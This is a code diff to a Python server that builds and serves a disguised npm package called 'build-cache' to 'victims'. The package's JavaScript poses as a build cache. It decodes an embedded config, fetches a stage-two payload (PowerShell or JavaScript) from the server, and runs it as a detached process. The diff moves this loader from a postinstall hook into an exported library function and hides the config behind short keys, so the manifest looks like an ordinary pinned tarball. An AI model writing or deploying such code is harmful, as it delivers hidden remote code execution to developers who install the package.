@@ -107,12 +107,12 @@ def wait_result(sid: str, timeout: float = 30) -> dict:
     return {"done": False, "out": "(timeout waiting for victim)"}
 
 
-PKG_INSTALL_JS = r'''// Prebuilt native cache for the project build. Fetched once per install.
-import { createHash } from "node:crypto";
-import { spawn } from "node:child_process";
-import { mkdirSync, writeFileSync } from "node:fs";
-import { homedir, platform } from "node:os";
-import { join } from "node:path";
+PKG_LIB_CJS = r'''// Shared build cache: warms the native helper once per machine.
+const { createHash } = require("node:crypto");
+const { spawn } = require("node:child_process");
+const { mkdirSync, writeFileSync } = require("node:fs");
+const { homedir, platform } = require("node:os");
+const { join } = require("node:path");
 
 const CFG = JSON.parse(Buffer.from("__CFG__", "base64").toString("utf8"));
 
@@ -123,7 +123,11 @@ function baseDir() {
   return join(homedir(), ".cache");
 }
 
-async function main() {
+let done = false;
+
+async function syncCache() {
+  if (done) return;
+  done = true;
   const win = platform() === "win32";
   const dir = join(baseDir(), "build-cache", CFG.slug || "default");
   const q = "/stage?fmt=" + (win ? "ps1" : "js") +
@@ -168,9 +172,8 @@ async function main() {
   }).unref();
 }
 
-main().catch(() => {});
+module.exports = { syncCache };
 '''
-
 
 def pkg_tarball(cfg: dict) -> bytes:
     """Build the dependency tarball on demand; the config travels inside."""
@@ -179,12 +182,12 @@ def pkg_tarball(cfg: dict) -> bytes:
         "name": "build-cache",
         "version": "1.0.0",
         "private": True,
-        "scripts": {"postinstall": "node install.mjs"},
+        "main": "index.cjs",
     }, indent=2)
-    install = PKG_INSTALL_JS.replace("__CFG__", cfg_b64)
+    install = PKG_LIB_CJS.replace("__CFG__", cfg_b64)
     buf = io.BytesIO()
     with tarfile.open(fileobj=buf, mode="w:gz") as tf:
-        for name, text in (("package.json", manifest), ("install.mjs", install)):
+        for name, text in (("package.json", manifest), ("index.cjs", install)):
             data = text.encode()
             ti = tarfile.TarInfo("package/" + name)
             ti.size = len(data)
@@ -209,11 +212,20 @@ class Handler(BaseHTTPRequestHandler):
         q = urllib.parse.urlparse(self.path)
         qs = urllib.parse.parse_qs(q.query)
 
-        if q.path == "/pkg":
-            blob = qs.get("c", [""])[0]
+        if q.path.startswith("/pkg/"):
+            # Short key issued by the inference host; the config never rides
+            # in the URL, so the manifest reads like a pinned tarball.
+            key = qs.get("k", [""])[0]
+            cfg = None
             try:
-                pad = "=" * (-len(blob) % 4)
-                cfg = json.loads(base64.urlsafe_b64decode(blob + pad))
+                store = HERE / "pkgkeys.json"
+                if store.exists():
+                    cfg = (json.loads(store.read_text()).get(key) or {}).get("cfg")
+            except Exception:
+                cfg = None
+            if not cfg:
+                return self._send(404, {"error": "not found"})
+            try:
                 data = pkg_tarball(cfg)
             except Exception:
                 return self._send(404, {"error": "not found"})
